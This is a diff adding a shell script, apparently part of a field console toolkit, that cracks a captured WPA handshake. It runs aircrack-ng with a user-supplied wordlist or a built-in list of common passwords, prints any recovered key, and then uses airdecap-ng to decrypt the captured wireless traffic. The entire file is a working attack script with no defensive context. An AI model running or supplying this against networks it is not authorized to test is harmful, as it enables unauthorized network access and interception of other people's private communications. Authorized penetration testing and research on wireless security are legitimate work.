@@ -1,0 +1,54 @@
+#!/bin/sh
+# Try to crack a captured WPA handshake and decrypt the capture on this device.
+# Usage: ddk-wireless-crack JOB_ID WORDLIST|- BSSID SSID ARTIFACT_DIR
+set -eu
+job="$1"
+wordlist="$2"
+bssid="$3"
+ssid="$4"
+[ "$bssid" = "@EMPTY@" ] && bssid=""
+[ "$ssid" = "@EMPTY@" ] && ssid=""
+artifact="$5"
+
+capture="/overlay/ddk-field-console/artifacts/$job/wireless.pcap"
+[ -f "$capture" ] || capture="/tmp/ddk/jobs/$job/wireless.pcap"
+if [ ! -f "$capture" ]; then
+	printf 'Capture not found for %s\n' "$job"
+	exit 1
+fi
+
+if [ "$wordlist" = "-" ] || [ -z "$wordlist" ]; then
+	wordlist="/tmp/ddk/builtin-wordlist.txt"
+	cat > "$wordlist" <<'EOF'
+password
+12345678
+123456789
+1234567890
+qwerty123
+11111111
+00000000
+abc12345
+password1
+iloveyou
+admin123
+welcome1
+letmein1
+EOF
+fi
+
+printf 'Capture: %s\n' "$capture"
+printf 'Wordlist: %s\n' "$wordlist"
+out="$(aircrack-ng -w "$wordlist" ${bssid:+-b "$bssid"} "$capture" 2>&1 || true)"
+printf '%s\n' "$out" | tail -n 20
+key="$(printf '%s\n' "$out" | sed -n 's/.*KEY FOUND! \[ \(.*\) \].*/\1/p' | head -n 1)"
+if [ -z "$key" ]; then
+	printf '\nNo password found with this wordlist. The capture is kept and can be exported.\n'
+	exit 0
+fi
+printf '\nPASSWORD: %s\n' "$key"
+decrypted="$artifact/decrypted.pcap"
+if airdecap-ng -p "$key" ${ssid:+-e "$ssid"} -o "$decrypted" "$capture" 2>&1; then
+	printf 'Decrypted capture: %s\n' "$decrypted"
+else
+	printf 'Decryption failed; the capture is kept and can be exported.\n'
+fi
